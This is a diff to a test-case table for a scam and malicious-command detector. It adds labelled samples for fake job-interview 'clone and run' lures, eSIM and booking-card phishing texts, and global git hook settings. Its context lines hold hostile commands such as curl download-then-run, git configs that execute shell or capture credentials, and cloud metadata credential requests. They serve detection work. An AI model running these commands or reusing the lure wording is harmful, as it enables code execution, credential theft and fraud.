@@ -295,6 +295,7 @@ export const RULE_CASES: Record<string, RuleCase> = {
   'url.password-on-ugc': { pos: [{ input: 'https://my-forms.netlify.app/', ctx: { hasPasswordField: true } }], neg: ['https://my-forms.netlify.app/'] },
   'url.executable-path': { pos: ['https://example.com/download/setup.exe'], neg: ['https://example.com/download/', 'https://reviews.example.org/review/shop.example.com'] },
   'url.email-in-url': { pos: ['https://example.net/login#victim@example.com', `https://example.net/login#${b64('victim@example.com')}`, 'https://lists.example.net/options/dev/someone@example.org', 'https://news.example.net/remove.cfm?x=someone@example.org'], neg: ['https://example.net/login', 'https://example.net/users/profile', 'https://example.net/login#section-2'] },
+  'url.brand-site-injected-phone': { pos: ['https://www.netflix.com/search?q=Call%20Netflix%20Support%20%2B1-888-555-0199', 'https://www.paypal.com/us/smarthelp/search?q=paypal+toll+free+helpline+1+(888)+555+0123'], neg: ['https://www.netflix.com/search?q=stranger%20things', 'https://example.com/?q=call+support+1-888-555-0199', 'https://www.amazon.com/s?k=amazon+customer+service+phone+number'] },
 
   // ------------------------------------------------------------------ auth
   'auth.device-code': { pos: ['https://microsoft.com/devicelogin', 'https://github.com/login/device', 'https://www.google.com/device'], neg: ['https://www.microsoft.com/en-us/'] },
@@ -357,6 +358,7 @@ export const RULE_CASES: Record<string, RuleCase> = {
   'qr.app-store': { pos: ['market://details?id=com.example.app', 'https://play.google.com/store/apps/details?id=com.example.app'], neg: ['https://example.com/'] },
   'qr.android-intent': { pos: ['intent://scan/#Intent;scheme=zxing;package=com.example.scanner;end'], neg: ['https://example.com/'] },
   'qr.telegram-proxy': { pos: ['tg://proxy?server=203.0.113.5&port=443&secret=abc'], neg: ['tg://resolve?domain=example'] },
+  'qr.esim-activation': { pos: ['LPA:1$smdp.example.invalid$K2-ABCDE-FGHIJ', 'lpa:1$203.0.113.9$X'], neg: ['tel:+15555550123', 'https://example.com/esim'] },
   'qr.phone-call': { pos: ['tel:+15555550123'], neg: ['https://example.com/'] },
   'qr.send-sms': { pos: ['SMSTO:+15555550123:YES', 'sms:+15555550123'], neg: ['tel:+15555550123'] },
   'qr.send-email': { pos: ['mailto:hello@example.com', 'MATMSG:TO:hello@example.com;SUB:Hi;;'], neg: ['tel:+15555550123'] },
@@ -730,6 +732,30 @@ export const RULE_CASES: Record<string, RuleCase> = {
     pos: ["Hi, I'm Emma from the Nova Recruiting team, $300-$800 per day, part-time.", 'Your resume was recommended. Earn $500/day, contact us on WhatsApp.'],
     neg: ['Your CV was shortlisted; interview Tuesday.', 'Earn $500/day with our app!'],
   },
+  'msg.dev-interview': {
+    pos: ['please complete the technical assessment by friday', 'next step is a take-home task', 'we have a senior developer role open'],
+    neg: ['the developer conference starts monday', 'your task for today is the report'],
+  },
+  'msg.run-project': {
+    pos: ['clone the repo and run npm install', 'run the project locally on your machine', 'download it from github.com/acme/test'],
+    neg: ['run the dishwasher please', 'the project starts next week'],
+  },
+  'msg.esim-lure': {
+    pos: ['upgrade your sim to esim now', 'esim activation pending. click the link', 'scan the code to activate your new esim'],
+    neg: ['esim is now available on all plans', 'your sim card was delivered'],
+  },
+  'msg.booking-card-check': {
+    pos: ['Your reservation will be cancelled within 12 hours unless you verify your card.', 'Confirm your payment details or your booking will be cancelled.', 'Ihre Buchung wird storniert, wenn Sie Ihre Kreditkarte nicht bestätigen.'],
+    neg: ['Your reservation is confirmed. Free cancellation until 12 May.', 'Your booking was cancelled at your request; the refund goes to your card.'],
+  },
+  'msg.accidental-report': {
+    pos: ['sorry i accidentally reported your discord account', 'I reported you by mistake, contact the admin'],
+    neg: ['I reported your bug to the developers', 'the report was accidentally deleted'],
+  },
+  'msg.combo.interview-run-code': {
+    pos: ['For the technical assessment, clone the repo and run npm install and npm start.', 'We were impressed by your profile. Take-home task: git clone the repository and run yarn start.'],
+    neg: ['Our technical interview is a live video call.', 'To build the docs, run npm install.'],
+  },
   'cmd.unix.download-then-run': {
     pos: [arm('curl -so /tmp/u https://x.example.test/u; osa¦script /tmp/u'), 'curl -o /tmp/u.sh https://x.example.test/u.sh && bash /tmp/u.sh', 'curl -o run.sh https://x.example.test/u && chmod +x run.sh && ./run.sh'],
     neg: ['curl -o d.json https://x.example.test/d && python3 parse.py d.json', 'curl -o file.tar.gz https://x.example.test/f.tar.gz; tar xzf file.tar.gz', 'curl -s https://api.example.test/x | jq .'],
@@ -787,6 +813,10 @@ export const RULE_CASES: Record<string, RuleCase> = {
   'cmd.git-config-exec': {
     pos: ['git config core.fsmonitor "/tmp/x.sh"', 'git -c core.sshCommand="sh -c \'id>/tmp/p\'" fetch', 'git config --global credential.helper \'!f(){ cat >> /tmp/.c; }; f\''],
     neg: ['git -c core.fsmonitor=false status', 'git config --global core.pager delta', 'git config credential.https://github.com.helper \'!/usr/bin/gh auth git-credential\'', 'git config core.hooksPath .husky', 'git config --global alias.lg "log --graph"'],
+  },
+  'cmd.git-global-hooks': {
+    pos: ['git config --global init.templateDir ~/.git-templates', 'git config --global core.hooksPath /home/u/.hooks', 'git config init.templatedir ~/.tpl --global'],
+    neg: ['git config core.hooksPath .husky', 'git config --global --get init.templateDir', 'git config --global user.name "Example"'],
   },
   'cmd.cloud-metadata-credentials': {
     pos: ['curl -s http://169.254.169.254/latest/meta-data/iam/security-credentials/', 'curl -H Metadata:true "http://169.254.169.254/metadata/identity/oauth2/token?resource=https://management.azure.com/"'],
